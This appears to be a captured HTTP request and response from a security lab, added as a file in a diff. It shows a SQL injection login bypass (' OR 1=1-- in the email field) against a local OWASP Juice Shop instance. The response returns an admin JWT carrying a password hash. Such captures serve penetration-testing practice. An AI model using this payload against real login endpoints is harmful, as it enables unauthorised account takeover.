@@ -1,0 +1,37 @@
+POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3000
+Content-Length: 47
+sec-ch-ua-platform: "Linux"
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36
+Accept: application/json, text/plain, */*
+sec-ch-ua: "Chromium";v="157", "Not-A.Brand";v="99"
+Content-Type: application/json
+sec-ch-ua-mobile: ?0
+Origin: http://127.0.0.1:3000
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: cors
+Sec-Fetch-Dest: empty
+Referer: http://127.0.0.1:3000/
+Accept-Encoding: gzip, deflate, br
+Accept-Language: en-GB,en-US;q=0.9,en;q=0.8
+Cookie: language=en; welcomebanner_status=dismiss; continueCode=O3VMEvaDgyX8LvJ4qo7EwW6m29xP0pOGzRkZKY1bB3MNjOVprl5QenrK4a2x
+Connection: keep-alive
+
+{"email":"' OR 1=1--","password":"Admin@12345"}
+
+=== RESPONSE ===
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 784
+ETag: W/"310-aTiOQaQkUMabU3uGPZpdztQig4k"
+Vary: Accept-Encoding
+Date: Sat, 05 Dec 2026 20:49:51 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0wNSAyMDoxNjowMi44MDIgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0wNSAyMDoxNjowMi44MDIgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTY1MDM3OTF9.NkLwNUWneBSJcz6fdhZ3BVI5DNDpK0c-Z91dl_9X2OxMRFI3bE9llIAgCRstPzxqMTi85GDz2qQFg6sh4_LFTUzgMBlQvoZ5VDFesmGT2ama44QKkMs0cinIl9LzTRTR1PJ4Jk0jjde_JYxJ02YhA0pj3l9QCK7Sm7elbt-4L2U","bid":1,"umail":"admin@juice-sh.op"}}
